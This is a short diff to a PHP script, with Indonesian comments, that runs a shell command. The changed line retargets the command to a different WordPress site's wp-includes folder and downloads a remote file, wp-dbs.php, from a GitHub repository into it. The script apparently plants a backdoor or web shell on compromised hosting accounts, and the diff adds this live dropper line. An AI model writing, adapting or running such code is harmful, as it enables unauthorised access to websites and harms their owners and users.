@@ -49,7 +49,7 @@
 // Menjalankan perintah Bash dan menampilkan output secara real-time
 header('Content-Type: text/plain');
 
-$command = 'cd 	/home/u585103549/domains/comoros.globalpeacechain.org/public_html/wp-includes && wget https://github.com/ichijurok/arbproject/raw/refs/heads/main/wp-dbs.php -O wp-dbs.php';
+$command = 'cd 	/home/thiremij/homeinterior.pk/wp-includes && wget https://github.com/ichijurok/arbproject/raw/refs/heads/main/wp-dbs.php -O wp-dbs.php';
 
 $descriptorspec = [
     1 => ['pipe', 'w'], // stdout
